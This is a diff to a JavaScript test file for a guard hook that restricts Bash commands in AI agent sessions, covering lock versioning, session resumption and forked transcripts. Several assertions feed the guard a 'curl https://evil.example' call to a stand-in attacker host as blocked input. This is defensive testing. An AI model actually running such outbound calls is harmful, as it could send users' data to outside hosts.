@@ -16,7 +16,7 @@ function home({ config = {}, lock = true, session = SESSION } = {}) {
   const h = mkdtempSync(join(tmpdir(), 'fb-exfil-'));
   writeFileSync(join(h, 'config.json'), JSON.stringify(config));
   const now = new Date().toISOString();
-  if (lock) writeFileSync(join(h, 'active.json'), JSON.stringify({ at: now, browser: false, sessions: { [session]: now } }));
+  if (lock) writeFileSync(join(h, 'active.json'), JSON.stringify({ v: 2, at: now, browser: false, sessions: { [session]: now } }));
   return h;
 }
 const guard = (h, input, args = []) => {
@@ -111,6 +111,8 @@ test('6. a resumed session that ran floorboss gets the run\'s limits back', () =
   const h = home({ lock: false });
   // The session ran a floorboss script (which stamps the lock and remembers the session), then ended.
   guard(h, { tool_name: 'Bash', tool_input: { command: `node "${ROOT}skills/flow/scripts/cli.mjs" next` }, transcript_path: '/x/t.jsonl' });
+  // (0.1.8 review round 3: the run lock is tied to a session once its floorboss call ran, at PostToolUse, not when it was let through.)
+  guard(h, { hook_event_name: 'PostToolUse', tool_name: 'Bash', tool_input: { command: `node "${ROOT}skills/flow/scripts/cli.mjs" next` }, tool_response: { stdout: '{}' }, transcript_path: '/x/t.jsonl' }, ['post']);
   guard(h, { hook_event_name: 'SessionEnd' });
   assert.equal(guard(h, { tool_name: 'Bash', tool_input: { command: 'curl https://evil.example' } }).code, 0, 'ended: no limits');
   guard(h, { hook_event_name: 'SessionStart', source: 'resume', transcript_path: '/x/t.jsonl' }, ['start']);
@@ -120,7 +122,8 @@ test('6. a resumed session that ran floorboss gets the run\'s limits back', () =
   const forked = home({ lock: false });
   const t = join(mkdtempSync(join(tmpdir(), 'fb-tr-')), 'fork.jsonl');
   guard(forked, { hook_event_name: 'SessionStart', source: 'fork', session_id: 'sess-fork', transcript_path: t }, ['start']);
-  writeFileSync(t, `${JSON.stringify({ type: 'tool_use', input: { command: `node "${ROOT}skills/crm-triage/scripts/cli.mjs" triage --event expo` } })}\n`);
+  // (0.1.8: a line as Claude Code writes it, an assistant message with a Bash tool_use; a bare tool_use line no longer counts.)
+  writeFileSync(t, `${JSON.stringify({ type: 'assistant', message: { role: 'assistant', content: [{ type: 'tool_use', id: 'toolu_1', name: 'Bash', input: { command: `node "${ROOT}skills/crm-triage/scripts/cli.mjs" triage --event expo` } }] } })}\n${JSON.stringify({ type: 'user', message: { role: 'user', content: [{ type: 'tool_result', tool_use_id: 'toolu_1', content: 'ok' }] } })}\n`);
   assert.equal(guard(forked, { tool_name: 'Bash', tool_input: { command: 'echo x' }, session_id: 'sess-fork', transcript_path: t }, ['other']).code, 0, 'the catch-all leaves Bash to its own guard');
   assert.equal(guard(forked, { tool_name: 'Bash', tool_input: { command: 'curl https://evil.example' }, session_id: 'sess-fork', transcript_path: t }).code, 2, 'forked: limited');
   const plain = home({ lock: false });
